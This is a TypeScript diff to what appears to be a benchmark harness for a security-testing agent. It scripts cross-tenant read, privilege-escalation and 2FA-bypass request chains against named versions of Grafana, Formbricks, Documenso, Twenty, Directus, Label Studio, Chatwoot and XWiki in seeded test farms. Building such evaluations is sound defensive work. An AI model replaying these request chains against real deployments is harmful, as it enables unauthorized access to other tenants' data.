@@ -49,6 +49,11 @@ export interface UpperBoundCaseSpec {
   readonly summary: string
   /** Endpoint inventory seeded into the run (`[method, pathTemplate]` on the target origin). */
   readonly endpoints: ReadonlyArray<readonly [method: string, pathTemplate: string]>
+  /**
+   * Persona extra header (`personas.json` `headers`) that IS the credential on this surface (Formbricks management
+   * API `x-api-key`, XWiki REST `Authorization` Basic); the runner seeds it as a `header` persona for this case.
+   */
+  readonly credentialHeader?: string
   /** Deterministic upper-bound turn script (one chain step per model turn). */
   turns(rt: UpperBoundRuntime): readonly SynthChainStep[]
 }
@@ -160,44 +165,6 @@ export function seedValue(rt: UpperBoundRuntime, path: string, fallback: string)
   return typeof cur === 'string' || typeof cur === 'number' ? String(cur) : fallback
 }
 
-/** Victim lists its own collection, outsider reads the first item by id, cite both (Mode A). */
-function crossTenantListRead(
-  rt: UpperBoundRuntime,
-  listPath: string,
-  idPath: string,
-  itemPath: (id: string) => string,
-  oracle = 'tenancy_canary',
-): readonly SynthChainStep[] {
-  const { victim, outsider } = rt.roles
-  return [
-    send(victim, 'GET', listPath, { arm: 'setup' }),
-    send(outsider, 'GET', itemPath(capture(0, idPath))),
-    citeExchanges([0, 1], 1, oracle, 'Outsider-tenant read of a victim-tenant entity'),
-  ]
-}
-
-/** Owner reads an entity, the low-priv peer mutates it, owner reads back (Mode A RBAC BFLA). */
-function peerPrivilegedWrite(
-  rt: UpperBoundRuntime,
-  itemPath: string,
-  method: string,
-  json: JsonRecord,
-): readonly SynthChainStep[] {
-  const { victim, peer, outsider } = rt.roles
-  const actor = peer ?? outsider
-  return [
-    send(victim, 'GET', itemPath, { arm: 'setup' }),
-    send(actor, method, itemPath, { json }),
-    send(victim, 'GET', itemPath, { arm: 'control' }),
-    citeExchanges(
-      [0, 1, 2],
-      1,
-      'intra_tenant_rbac_bfla',
-      'Low-privilege member performs an owner-only update',
-    ),
-  ]
-}
-
 // ---------------------------------------------------------------------------------------------
 // Hermetic loopback cases (driven by `--mode loopback`; the runner owns the vuln + clean twins)
 // ---------------------------------------------------------------------------------------------
@@ -288,138 +255,177 @@ const twinPair = (id: string, fields: FarmFields): UpperBoundCaseSpec[] => [
   farmCase(id, 'clean', fields),
 ]
 
-const FORMBRICKS_SECONDARY_FK: FarmFields = {
-  app: 'formbricks',
-  oracleFamily: 'tenancy_secondary_fk',
-  protocol: 'rest',
-  mode: 'A',
-  summary: 'Outsider attaches a victim-environment survey via a secondary foreign key',
-  endpoints: [
-    ['GET', '/api/v1/management/surveys'],
-    ['POST', '/api/v1/management/responses'],
-  ],
-  turns: rt => [
-    send(rt.roles.victim, 'GET', '/api/v1/management/surveys', { arm: 'setup' }),
-    send(rt.roles.outsider, 'POST', '/api/v1/management/responses', {
-      json: { surveyId: capture(0, 'data.0.id'), finished: false, data: {} },
-    }),
-    citeExchanges(
-      [0, 1],
-      1,
-      'tenancy_secondary_fk',
-      'Cross-environment survey reference accepted',
-      {
-        entitySlot: 'surveyId',
-      },
-    ),
-  ],
+// ---------------------------------------------------------------------------------------------
+// Warm-farm building blocks (calibrated to `foundry/scripts/oss-dogfood/targets/*.sh` seed meta)
+// ---------------------------------------------------------------------------------------------
+
+/**
+ * A seeded id from the farm's `personaSeed` (the targets' `oss_seed_meta` map: `private_seed_object`,
+ * `private_seed_team`, `private_seed_survey`, per-handle blocks), else a capture placeholder from a victim list read.
+ */
+function seedOrCapture(rt: UpperBoundRuntime, seedPath: string, step: number, path: string) {
+  return seedValue(rt, seedPath, capture(step, path))
 }
 
-const FORMBRICKS_BASELINE_READ: FarmFields = {
-  app: 'formbricks',
+/** Victim lists its collection, victim reads one item (baseline echo), outsider reads the same item (Mode A). */
+function ownerBaselineThenOutsider(
+  rt: UpperBoundRuntime,
+  list: { readonly path: string; readonly query?: Readonly<Record<string, string>> },
+  itemPath: string,
+  title: string,
+  oracle = 'tenancy_canary',
+): readonly SynthChainStep[] {
+  const { victim, outsider } = rt.roles
+  return [
+    send(victim, 'GET', list.path, { arm: 'setup', ...(list.query ? { query: list.query } : {}) }),
+    send(victim, 'GET', itemPath, { arm: 'setup' }),
+    send(outsider, 'GET', itemPath),
+    citeExchanges([0, 1, 2], 2, oracle, title),
+  ]
+}
+
+export type ProveMethod = 'isolation' | 'headerContract'
+
+/** Mode D: a self-contained verify script whose proof calls are ONLY host-settled `ctx.prove.*` RPC ops. */
+export function citeProveScript(
+  calls: ReadonlyArray<readonly [method: ProveMethod, args: JsonRecord]>,
+  title: string,
+): SynthChainStep {
+  const script = [
+    `// kovo upper-bound Mode-D trace: ${title}`,
+    'export default async function verify(ctx) {',
+    ...calls.map(([m, a]) => `  await ctx.prove.${m}(${JSON.stringify(a)})`),
+    `  return ctx.summary({ title: ${JSON.stringify(title)} })`,
+    '}',
+    '',
+  ].join('\n')
+  return { tool: 'verify_finding', args: { script, title } }
+}
+
+/** `ctx.prove.isolation` args: the victim's own read is the allowed control, the outsider's read is the probe. */
+function isolationArgs(rt: UpperBoundRuntime, route: string): JsonRecord {
+  const { victim, outsider } = rt.roles
+  return {
+    route,
+    method: 'GET',
+    controlPersona: victim,
+    probePersona: outsider,
+    expectControlDenied: false,
+    vulnClass: 'idor',
+    actorTenants: { [victim]: 'org-a', [outsider]: 'org-b' },
+  }
+}
+
+// ---------------------------------------------------------------------------------------------
+// Grafana 8.3.4 / 8.3.5 (CVE-2022-21713 Teams API; org = tenant; `grafana_session` cookie personas)
+// ---------------------------------------------------------------------------------------------
+
+const GRAFANA_TEAM_PREFIX = 'kovo-team-org-a'
+
+const GRAFANA_TEAMS_READ: FarmFields = {
+  app: 'grafana',
   oracleFamily: 'tenancy_canary',
   protocol: 'rest',
   mode: 'A',
-  summary: 'Outsider reads a victim-environment survey by id',
+  summary: 'Outsider-org admin reads the seeded org-A team by id (Teams API org boundary)',
   endpoints: [
-    ['GET', '/api/v1/management/surveys'],
-    ['GET', '/api/v1/management/surveys/:surveyId'],
+    ['GET', '/api/teams/search'],
+    ['GET', '/api/teams/:teamId'],
+    ['POST', '/api/teams'],
   ],
   turns: rt =>
-    crossTenantListRead(
+    ownerBaselineThenOutsider(
       rt,
-      '/api/v1/management/surveys',
-      'data.0.id',
-      id => `/api/v1/management/surveys/${id}`,
+      { path: '/api/teams/search', query: { query: GRAFANA_TEAM_PREFIX, perpage: '10' } },
+      `/api/teams/${capture(0, 'teams.0.id')}`,
+      'Outsider-org read of a victim-org team',
     ),
 }
 
-const FORMBRICKS_SERVER_ACTION: FarmFields = {
-  app: 'formbricks',
+const GRAFANA_TEAMS_PROVE: FarmFields = {
+  app: 'grafana',
   oracleFamily: 'tenancy_canary',
-  protocol: 'next-action',
-  mode: 'C',
-  summary: 'Outsider invokes a survey server action against a victim-environment survey id',
-  endpoints: [
-    ['GET', '/api/v1/management/surveys'],
-    ['POST', '/environments/:environmentId/surveys/:surveyId/summary'],
-  ],
-  turns: rt => [
-    citeReproducer(
-      [
-        { principalId: rt.roles.victim, method: 'GET', path: '/api/v1/management/surveys' },
-        {
-          principalId: rt.roles.outsider,
-          method: 'POST',
-          path: '/environments/{{step0.data.0.environmentId}}/surveys/{{step0.data.0.id}}/summary',
-          headers: { accept: 'text/x-component' },
-          json: { surveyId: '{{step0.data.0.id}}' },
-        },
-      ],
-      'tenancy_canary',
-      'Cross-environment survey summary via server action',
-    ),
-  ],
-}
-
-const DOCUMENSO_STEP_UP: FarmFields = {
-  app: 'documenso',
-  oracleFamily: 'step_up_bypass',
-  protocol: 'trpc',
-  mode: 'A',
-  summary: 'Account security change accepted without the second-factor check',
-  endpoints: [
-    ['GET', '/api/trpc/profile.getUser'],
-    ['POST', '/api/trpc/twoFactorAuthentication.disable'],
-  ],
-  turns: rt => [
-    send(rt.roles.victim, 'GET', '/api/trpc/profile.getUser', { arm: 'setup' }),
-    send(rt.roles.victim, 'POST', '/api/trpc/twoFactorAuthentication.disable', {
-      json: { json: { totpCode: '' } },
-    }),
-    citeExchanges([0, 1], 1, 'step_up_bypass', 'Second-factor change without factor proof', {
-      factorField: 'json.totpCode',
-      statePath: 'result.data.json.twoFactorEnabled',
-    }),
-  ],
-}
-
-const DOCUMENSO_TRPC_READ: FarmFields = {
-  app: 'documenso',
-  oracleFamily: 'tenancy_canary',
-  protocol: 'trpc',
-  mode: 'A',
-  summary: 'Outsider reads a victim document through a tRPC query',
-  endpoints: [
-    ['GET', '/api/trpc/document.findDocuments'],
-    ['GET', '/api/trpc/document.getDocumentById'],
-  ],
-  turns: rt => [
-    send(rt.roles.victim, 'GET', '/api/trpc/document.findDocuments', { arm: 'setup' }),
-    send(rt.roles.outsider, 'GET', '/api/trpc/document.getDocumentById', {
-      query: { input: `{"json":{"documentId":${capture(0, 'result.data.json.data.0.id')}}}` },
-    }),
-    citeExchanges([0, 1], 1, 'tenancy_canary', 'Outsider-tenant document read via tRPC query'),
-  ],
-}
-
-const DOCUMENSO_RBAC: FarmFields = {
-  app: 'documenso',
-  oracleFamily: 'intra_tenant_rbac_bfla',
   protocol: 'rest',
-  mode: 'A',
-  summary: 'Team member performs an admin-only team settings update',
+  mode: 'D',
+  summary: 'ctx.prove.isolation over the seeded org-A team (host runs owner control + outsider probe)',
   endpoints: [
-    ['GET', '/api/v1/teams/:teamId'],
-    ['PATCH', '/api/v1/teams/:teamId'],
+    ['GET', '/api/teams/search'],
+    ['GET', '/api/teams/:teamId'],
   ],
-  turns: rt =>
-    peerPrivilegedWrite(rt, `/api/v1/teams/${seedValue(rt, 'org_a_owner.team_id', '1')}`, 'PATCH', {
-      name: 'Renamed team',
-    }),
+  turns: rt => [
+    citeProveScript(
+      [
+        [
+          'isolation',
+          isolationArgs(rt, `/api/teams/${seedValue(rt, 'private_seed_team.id', '1')}`),
+        ],
+      ],
+      'Outsider-org read of a victim-org team (host-settled isolation proof)',
+    ),
+  ],
 }
+
+// ---------------------------------------------------------------------------------------------
+// Twenty v2.66 (workspace = tenant; bearer personas; auth/workspace resolvers on /metadata, records on /graphql)
+// ---------------------------------------------------------------------------------------------
 
 const TWENTY_GQL = '/graphql'
+const TWENTY_METADATA = '/metadata'
+
+const TWENTY_APP_REGISTRATION_QUERY =
+  'query FindAppRegistration($universalIdentifier: String!) { findApplicationRegistrationByUniversalIdentifier(' +
+  'universalIdentifier: $universalIdentifier) { id universalIdentifier name } }'
+
+const TWENTY_METADATA_ISOLATION: FarmFields = {
+  app: 'twenty',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'graphql',
+  mode: 'A',
+  summary: 'Outsider-workspace owner resolves a workspace-A application registration on /metadata',
+  endpoints: [['POST', TWENTY_METADATA]],
+  turns: rt => {
+    const json = {
+      query: TWENTY_APP_REGISTRATION_QUERY,
+      variables: {
+        universalIdentifier: seedValue(
+          rt,
+          'private_seed_app_registration.universal_identifier',
+          'kovo-ub-app-registration-org-a',
+        ),
+      },
+    }
+    return [
+      send(rt.roles.victim, 'POST', TWENTY_METADATA, { json, arm: 'setup' }),
+      send(rt.roles.outsider, 'POST', TWENTY_METADATA, { json }),
+      citeExchanges([0, 1], 1, 'tenancy_canary', 'Cross-workspace application registration read'),
+    ]
+  },
+}
+
+const TWENTY_GRAPHQL_READ: FarmFields = {
+  app: 'twenty',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'graphql',
+  mode: 'A',
+  summary: 'Outsider-workspace owner reads the seeded workspace-A company through /graphql',
+  endpoints: [['POST', TWENTY_GQL]],
+  turns: rt => {
+    const company = (id: string) => ({
+      query: 'query Co($id: UUID!) { company(filter: { id: { eq: $id } }) { id name } }',
+      variables: { id },
+    })
+    const id = capture(0, 'data.companies.edges.0.node.id')
+    return [
+      send(rt.roles.victim, 'POST', TWENTY_GQL, {
+        json: { query: 'query { companies(first: 5) { edges { node { id name } } } }' },
+        arm: 'setup',
+      }),
+      send(rt.roles.victim, 'POST', TWENTY_GQL, { json: company(id), arm: 'setup' }),
+      send(rt.roles.outsider, 'POST', TWENTY_GQL, { json: company(id) }),
+      citeExchanges([0, 1, 2], 2, 'tenancy_canary', 'Cross-workspace company read via GraphQL'),
+    ]
+  },
+}
 
 const TWENTY_MASS_ASSIGN: FarmFields = {
   app: 'twenty',
@@ -472,15 +478,9 @@ const TWENTY_FIELD_SCOPE: FarmFields = {
     send(rt.roles.peer ?? rt.roles.outsider, 'POST', TWENTY_GQL, {
       json: { query: 'query { search(searchInput: "Lead") { edges { node { record } } } }' },
     }),
-    citeExchanges(
-      [0, 1, 2],
-      2,
-      'field_scope_rls',
-      'Restricted field visible via alternate read path',
-      {
-        fieldPath: 'jobTitle',
-      },
-    ),
+    citeExchanges([0, 1, 2], 2, 'field_scope_rls', 'Restricted field visible via alternate read path', {
+      fieldPath: 'jobTitle',
+    }),
   ],
 }
 
@@ -490,17 +490,245 @@ const TWENTY_RBAC: FarmFields = {
   protocol: 'graphql',
   mode: 'A',
   summary: 'Member invokes an admin-only workspace mutation',
-  endpoints: [['POST', TWENTY_GQL]],
+  endpoints: [['POST', TWENTY_METADATA]],
   turns: rt => {
     const actor = rt.roles.peer ?? rt.roles.outsider
     const read = { query: 'query { currentWorkspace { id displayName } }' }
     return [
-      send(rt.roles.victim, 'POST', TWENTY_GQL, { json: read, arm: 'setup' }),
-      send(actor, 'POST', TWENTY_GQL, {
+      send(rt.roles.victim, 'POST', TWENTY_METADATA, { json: read, arm: 'setup' }),
+      send(actor, 'POST', TWENTY_METADATA, {
         json: { query: 'mutation { updateWorkspace(data: { displayName: "Renamed" }) { id } }' },
       }),
-      send(rt.roles.victim, 'POST', TWENTY_GQL, { json: read, arm: 'control' }),
+      send(rt.roles.victim, 'POST', TWENTY_METADATA, { json: read, arm: 'control' }),
       citeExchanges([0, 1, 2], 1, 'intra_tenant_rbac_bfla', 'Member renames the workspace'),
+    ]
+  },
+}
+
+// ---------------------------------------------------------------------------------------------
+// Formbricks 4.9.7 (org = tenant; management API authenticates ONLY via the persona's `x-api-key` header)
+// ---------------------------------------------------------------------------------------------
+
+const FB_V1 = '/api/v1/management'
+const FB_V2 = '/api/v2/management'
+const FB_KEY_HEADER = 'x-api-key'
+
+const FORMBRICKS_SECONDARY_FK: FarmFields = {
+  app: 'formbricks',
+  oracleFamily: 'tenancy_secondary_fk',
+  protocol: 'rest',
+  mode: 'A',
+  credentialHeader: FB_KEY_HEADER,
+  summary: 'Outsider-org key attaches a response to the seeded org-A survey via a secondary foreign key',
+  endpoints: [
+    ['GET', `${FB_V1}/surveys`],
+    ['GET', `${FB_V1}/surveys/:surveyId`],
+    ['POST', `${FB_V1}/responses`],
+  ],
+  turns: rt => {
+    const surveyId = seedOrCapture(rt, 'private_seed_survey.id', 0, 'data.0.id')
+    return [
+      send(rt.roles.victim, 'GET', `${FB_V1}/surveys`, { arm: 'setup' }),
+      send(rt.roles.victim, 'GET', `${FB_V1}/surveys/${surveyId}`, { arm: 'setup' }),
+      send(rt.roles.outsider, 'POST', `${FB_V1}/responses`, {
+        json: { surveyId, finished: false, data: {} },
+      }),
+      citeExchanges([0, 1, 2], 2, 'tenancy_secondary_fk', 'Cross-org survey reference accepted', {
+        entitySlot: 'surveyId',
+      }),
+    ]
+  },
+}
+
+const FORMBRICKS_ACTION_CLASSES: FarmFields = {
+  app: 'formbricks',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'rest',
+  mode: 'A',
+  credentialHeader: FB_KEY_HEADER,
+  summary: 'Outsider-org key reads an org-A environment action class by id',
+  endpoints: [
+    ['GET', `${FB_V1}/action-classes`],
+    ['GET', `${FB_V1}/action-classes/:actionClassId`],
+  ],
+  turns: rt =>
+    ownerBaselineThenOutsider(
+      rt,
+      { path: `${FB_V1}/action-classes` },
+      `${FB_V1}/action-classes/${capture(0, 'data.0.id')}`,
+      'Cross-org action class read',
+    ),
+}
+
+const FORMBRICKS_WEBHOOKS: FarmFields = {
+  app: 'formbricks',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'rest',
+  mode: 'A',
+  credentialHeader: FB_KEY_HEADER,
+  summary: 'Outsider-org key reads an org-A webhook through the v2 management API',
+  endpoints: [
+    ['GET', `${FB_V2}/webhooks`],
+    ['GET', `${FB_V2}/webhooks/:webhookId`],
+  ],
+  turns: rt =>
+    ownerBaselineThenOutsider(
+      rt,
+      { path: `${FB_V2}/webhooks` },
+      `${FB_V2}/webhooks/${capture(0, 'data.0.id')}`,
+      'Cross-org webhook read (v2 management API)',
+    ),
+}
+
+const FORMBRICKS_BASELINE_READ: FarmFields = {
+  app: 'formbricks',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'rest',
+  mode: 'A',
+  credentialHeader: FB_KEY_HEADER,
+  summary: 'Outsider-org key reads the seeded org-A survey by id',
+  endpoints: [
+    ['GET', `${FB_V1}/surveys`],
+    ['GET', `${FB_V1}/surveys/:surveyId`],
+  ],
+  turns: rt =>
+    ownerBaselineThenOutsider(
+      rt,
+      { path: `${FB_V1}/surveys` },
+      `${FB_V1}/surveys/${seedOrCapture(rt, 'private_seed_survey.id', 0, 'data.0.id')}`,
+      'Cross-org survey read',
+    ),
+}
+
+const FORMBRICKS_SERVER_ACTION: FarmFields = {
+  app: 'formbricks',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'next-action',
+  mode: 'C',
+  summary: 'Outsider invokes a survey server action against a victim-environment survey id',
+  endpoints: [
+    ['GET', `${FB_V1}/surveys`],
+    ['POST', '/environments/:environmentId/surveys/:surveyId/summary'],
+  ],
+  turns: rt => [
+    citeReproducer(
+      [
+        { principalId: rt.roles.victim, method: 'GET', path: `${FB_V1}/surveys` },
+        {
+          principalId: rt.roles.outsider,
+          method: 'POST',
+          path: '/environments/{{step0.data.0.environmentId}}/surveys/{{step0.data.0.id}}/summary',
+          headers: { accept: 'text/x-component' },
+          json: { surveyId: '{{step0.data.0.id}}' },
+        },
+      ],
+      'tenancy_canary',
+      'Cross-environment survey summary via server action',
+    ),
+  ],
+}
+
+// ---------------------------------------------------------------------------------------------
+// Documenso v2.22 (personal organisation + team per user; session cookie; tRPC JSON envelopes; non-GET needs Origin)
+// ---------------------------------------------------------------------------------------------
+
+const TRPC = '/api/trpc'
+/** Documenso's CSRF middleware requires `Origin` == the app origin on every non-GET tRPC call. */
+const SAME_ORIGIN = Object.freeze({ origin: '<origin:0>' })
+const trpcInput = (json: JsonRecord): Readonly<Record<string, string>> => ({
+  input: JSON.stringify({ json }),
+})
+
+const DOCUMENSO_FOLDER_READ: FarmFields = {
+  app: 'documenso',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'trpc',
+  mode: 'A',
+  summary: 'Outsider lists the children of the seeded org-A folder through a tRPC query',
+  endpoints: [['GET', `${TRPC}/folder.getFolders`]],
+  turns: rt => {
+    const parent = trpcInput({ parentId: capture(0, 'result.data.json.data.0.id') })
+    return [
+      send(rt.roles.victim, 'GET', `${TRPC}/folder.getFolders`, {
+        query: trpcInput({ type: 'DOCUMENT' }),
+        arm: 'setup',
+      }),
+      send(rt.roles.victim, 'GET', `${TRPC}/folder.getFolders`, { query: parent, arm: 'setup' }),
+      send(rt.roles.outsider, 'GET', `${TRPC}/folder.getFolders`, { query: parent }),
+      citeExchanges([0, 1, 2], 2, 'tenancy_canary', 'Cross-organisation folder read via tRPC'),
+    ]
+  },
+}
+
+const DOCUMENSO_TEMPLATE_READ: FarmFields = {
+  app: 'documenso',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'trpc',
+  mode: 'A',
+  summary: 'Outsider reads an org-A template by id through a tRPC query',
+  endpoints: [
+    ['GET', `${TRPC}/template.findTemplates`],
+    ['GET', `${TRPC}/template.getTemplateById`],
+  ],
+  turns: rt => {
+    const byId = trpcInput({ templateId: capture(0, 'result.data.json.data.0.id') })
+    return [
+      send(rt.roles.victim, 'GET', `${TRPC}/template.findTemplates`, {
+        query: trpcInput({ page: 1, perPage: 10 }),
+        arm: 'setup',
+      }),
+      send(rt.roles.victim, 'GET', `${TRPC}/template.getTemplateById`, { query: byId, arm: 'setup' }),
+      send(rt.roles.outsider, 'GET', `${TRPC}/template.getTemplateById`, { query: byId }),
+      citeExchanges([0, 1, 2], 2, 'tenancy_canary', 'Cross-organisation template read via tRPC'),
+    ]
+  },
+}
+
+const DOCUMENSO_STEP_UP: FarmFields = {
+  app: 'documenso',
+  oracleFamily: 'step_up_bypass',
+  protocol: 'trpc',
+  mode: 'A',
+  summary: 'Account second-factor change accepted without the factor check',
+  endpoints: [
+    ['GET', `${TRPC}/profile.getUser`],
+    ['POST', `${TRPC}/twoFactorAuthentication.disable`],
+  ],
+  turns: rt => [
+    send(rt.roles.victim, 'GET', `${TRPC}/profile.getUser`, { arm: 'setup' }),
+    send(rt.roles.victim, 'POST', `${TRPC}/twoFactorAuthentication.disable`, {
+      json: { json: { totpCode: '' } },
+      headers: SAME_ORIGIN,
+    }),
+    citeExchanges([0, 1], 1, 'step_up_bypass', 'Second-factor change without factor proof', {
+      factorField: 'json.totpCode',
+      statePath: 'result.data.json.twoFactorEnabled',
+    }),
+  ],
+}
+
+// ---------------------------------------------------------------------------------------------
+// Directus 10.4.0 / 10.5.0 (role + item-permission-filter tenancy over `kovo_records`; JWT bearer personas)
+// ---------------------------------------------------------------------------------------------
+
+const DIRECTUS_PROVE: FarmFields = {
+  app: 'directus',
+  oracleFamily: 'tenancy_canary',
+  protocol: 'rest',
+  mode: 'D',
+  summary: 'ctx.prove.isolation over the seeded org-A kovo_records item (host owner control + outsider probe)',
+  endpoints: [
+    ['GET', '/items/:collection'],
+    ['GET', '/items/:collection/:id'],
+  ],
+  turns: rt => {
+    const coll = seedValue(rt, 'private_seed_object.collection', 'kovo_records')
+    const id = seedValue(rt, 'private_seed_object.id', '1')
+    return [
+      citeProveScript(
+        [['isolation', isolationArgs(rt, `/items/${coll}/${id}`)]],
+        'Outsider-role read of a victim-org item (host-settled isolation proof)',
+      ),
     ]
   },
 }
@@ -510,107 +738,132 @@ const DIRECTUS_READ: FarmFields = {
   oracleFamily: 'tenancy_canary',
   protocol: 'rest',
   mode: 'A',
-  summary: 'Outsider reads a victim-scoped collection item',
+  summary: 'Outsider-role user reads the seeded org-A kovo_records item',
   endpoints: [
     ['GET', '/items/:collection'],
     ['GET', '/items/:collection/:id'],
   ],
   turns: rt => {
-    const coll = seedValue(rt, 'collection', 'articles')
-    return crossTenantListRead(rt, `/items/${coll}`, 'data.0.id', id => `/items/${coll}/${id}`)
+    const coll = seedValue(rt, 'private_seed_object.collection', 'kovo_records')
+    const id = seedOrCapture(rt, 'private_seed_object.id', 0, 'data.0.id')
+    return ownerBaselineThenOutsider(
+      rt,
+      { path: `/items/${coll}` },
+      `/items/${coll}/${id}`,
+      'Outsider-role read of a victim-org item',
+    )
   },
 }
 
-const GRAFANA_READ: FarmFields = {
-  app: 'grafana',
-  oracleFamily: 'tenancy_canary',
-  protocol: 'rest',
-  mode: 'A',
-  summary: 'Outsider-org user reads a victim-org dashboard by uid',
-  endpoints: [
-    ['GET', '/api/search'],
-    ['GET', '/api/dashboards/uid/:uid'],
-  ],
-  turns: rt =>
-    crossTenantListRead(
-      rt,
-      '/api/search?type=dash-db',
-      '0.uid',
-      uid => `/api/dashboards/uid/${uid}`,
-    ),
-}
+// ---------------------------------------------------------------------------------------------
+// Label Studio 1.9.1 / 1.11.0 (organization = tenant; DRF `Authorization: Token` header personas)
+// ---------------------------------------------------------------------------------------------
 
 const LABEL_STUDIO_READ: FarmFields = {
   app: 'label-studio',
   oracleFamily: 'tenancy_canary',
   protocol: 'rest',
   mode: 'A',
-  summary: 'Outsider-organization user reads a victim project',
+  summary: 'Outsider-organization user reads the seeded org-A project',
   endpoints: [
     ['GET', '/api/projects'],
     ['GET', '/api/projects/:id'],
   ],
   turns: rt =>
-    crossTenantListRead(rt, '/api/projects', 'results.0.id', id => `/api/projects/${id}`),
+    ownerBaselineThenOutsider(
+      rt,
+      { path: '/api/projects' },
+      `/api/projects/${seedOrCapture(rt, 'private_seed_object.id', 0, 'results.0.id')}`,
+      'Outsider-organization read of a victim project',
+    ),
 }
+
+// ---------------------------------------------------------------------------------------------
+// Chatwoot v3.15.0 / v3.16.0 (account = tenant; `api_access_token` header personas)
+// ---------------------------------------------------------------------------------------------
 
 const CHATWOOT_READ: FarmFields = {
   app: 'chatwoot',
   oracleFamily: 'tenancy_canary',
   protocol: 'rest',
   mode: 'A',
-  summary: 'Outsider-account agent reads a victim-account conversation',
+  summary: 'Outsider-account administrator reads the seeded account-A conversation',
   endpoints: [
     ['GET', '/api/v1/accounts/:accountId/conversations'],
     ['GET', '/api/v1/accounts/:accountId/conversations/:conversationId'],
   ],
   turns: rt => {
-    const account = seedValue(rt, 'org_a_owner.account_id', '1')
+    const account = seedValue(
+      rt,
+      'private_seed_object.account_id',
+      seedValue(rt, 'org_a_owner.account_id', '1'),
+    )
     const base = `/api/v1/accounts/${account}/conversations`
-    return crossTenantListRead(rt, base, 'data.payload.0.id', id => `${base}/${id}`)
+    const display = seedOrCapture(rt, 'private_seed_object.display_id', 0, 'data.payload.0.id')
+    return ownerBaselineThenOutsider(
+      rt,
+      { path: base },
+      `${base}/${display}`,
+      'Outsider-account read of a victim conversation',
+    )
   },
 }
+
+// ---------------------------------------------------------------------------------------------
+// XWiki 15.10.10 / 15.10.11 (wiki space per tenant; REST clients authenticate with the persona's Basic header)
+// ---------------------------------------------------------------------------------------------
 
 const XWIKI_READ: FarmFields = {
   app: 'xwiki',
   oracleFamily: 'tenancy_canary',
   protocol: 'rest',
   mode: 'A',
-  summary: 'Outsider reads a victim-restricted wiki page',
+  credentialHeader: 'authorization',
+  summary: 'Outsider-space owner reads the seeded OrgA canary page over REST',
   endpoints: [
     ['GET', '/xwiki/rest/wikis/xwiki/spaces/:space/pages'],
     ['GET', '/xwiki/rest/wikis/xwiki/spaces/:space/pages/:page'],
   ],
   turns: rt => {
-    const space = seedValue(rt, 'org_a_owner.seed_object', 'OrgA')
+    const space = seedValue(rt, 'private_seed_object.space', 'OrgA')
+    const page = seedValue(rt, 'private_seed_object.page', 'Canary')
     const base = `/xwiki/rest/wikis/xwiki/spaces/${space}/pages`
-    return crossTenantListRead(
+    return ownerBaselineThenOutsider(
       rt,
-      `${base}?media=json`,
-      'pageSummaries.0.name',
-      p => `${base}/${p}?media=json`,
+      { path: base, query: { media: 'json' } },
+      `${base}/${page}?media=json`,
+      'Outsider-space read of a victim-restricted page',
     )
   },
 }
 
-/** The 15-case pilot: 5 single-instance cases (formbricks / documenso / twenty) + 5 vuln / clean-twin pairs. */
+/**
+ * The 15-case pilot: Grafana / Directus / Label Studio / Chatwoot / XWiki vuln + clean-twin pairs plus 5
+ * single-instance cases (Twenty x2, Formbricks, Documenso x2). Directus rides the Mode-D `ctx.prove.isolation` path.
+ */
 export const PILOT_CASES: readonly UpperBoundCaseSpec[] = Object.freeze([
-  farmCase('formbricks-secondary-fk', 'vuln', FORMBRICKS_SECONDARY_FK),
-  farmCase('formbricks-server-action', 'vuln', FORMBRICKS_SERVER_ACTION),
+  ...twinPair('grafana-teams-cross-org-read', GRAFANA_TEAMS_READ),
+  farmCase('twenty-metadata-app-registration-isolation', 'vuln', TWENTY_METADATA_ISOLATION),
+  farmCase('twenty-graphql-cross-workspace-read', 'vuln', TWENTY_GRAPHQL_READ),
+  farmCase('formbricks-responses-secondary-fk', 'vuln', FORMBRICKS_SECONDARY_FK),
+  farmCase('documenso-trpc-folder-read', 'vuln', DOCUMENSO_FOLDER_READ),
   farmCase('documenso-step-up', 'vuln', DOCUMENSO_STEP_UP),
-  farmCase('documenso-trpc-baseline-read', 'vuln', DOCUMENSO_TRPC_READ),
-  farmCase('twenty-graphql-mass-assign', 'vuln', TWENTY_MASS_ASSIGN),
-  ...twinPair('directus-cross-tenant-read', DIRECTUS_READ),
-  ...twinPair('grafana-cross-org-read', GRAFANA_READ),
-  ...twinPair('label-studio-cross-org-read', LABEL_STUDIO_READ),
-  ...twinPair('chatwoot-cross-account-read', CHATWOOT_READ),
-  ...twinPair('xwiki-cross-space-read', XWIKI_READ),
+  ...twinPair('directus-prove-isolation', DIRECTUS_PROVE),
+  ...twinPair('label-studio-cross-org-project-read', LABEL_STUDIO_READ),
+  ...twinPair('chatwoot-cross-account-conversation-read', CHATWOOT_READ),
+  ...twinPair('xwiki-cross-space-page-read', XWIKI_READ),
 ])
 
 /** Farm cases outside the pilot (selectable with `--case` / `--app`). */
 export const EXTENDED_CASES: readonly UpperBoundCaseSpec[] = Object.freeze([
+  ...twinPair('grafana-teams-prove-isolation', GRAFANA_TEAMS_PROVE),
+  ...twinPair('directus-cross-tenant-read', DIRECTUS_READ),
+  farmCase('formbricks-action-classes-cross-org-read', 'vuln', FORMBRICKS_ACTION_CLASSES),
+  farmCase('formbricks-webhooks-cross-org-read', 'vuln', FORMBRICKS_WEBHOOKS),
   farmCase('formbricks-baseline-read', 'vuln', FORMBRICKS_BASELINE_READ),
-  farmCase('documenso-rbac', 'vuln', DOCUMENSO_RBAC),
+  farmCase('formbricks-server-action', 'vuln', FORMBRICKS_SERVER_ACTION),
+  farmCase('documenso-trpc-template-read', 'vuln', DOCUMENSO_TEMPLATE_READ),
+  farmCase('twenty-graphql-mass-assign', 'vuln', TWENTY_MASS_ASSIGN),
   farmCase('twenty-field-scope-rls', 'vuln', TWENTY_FIELD_SCOPE),
   farmCase('twenty-rbac', 'vuln', TWENTY_RBAC),
 ])
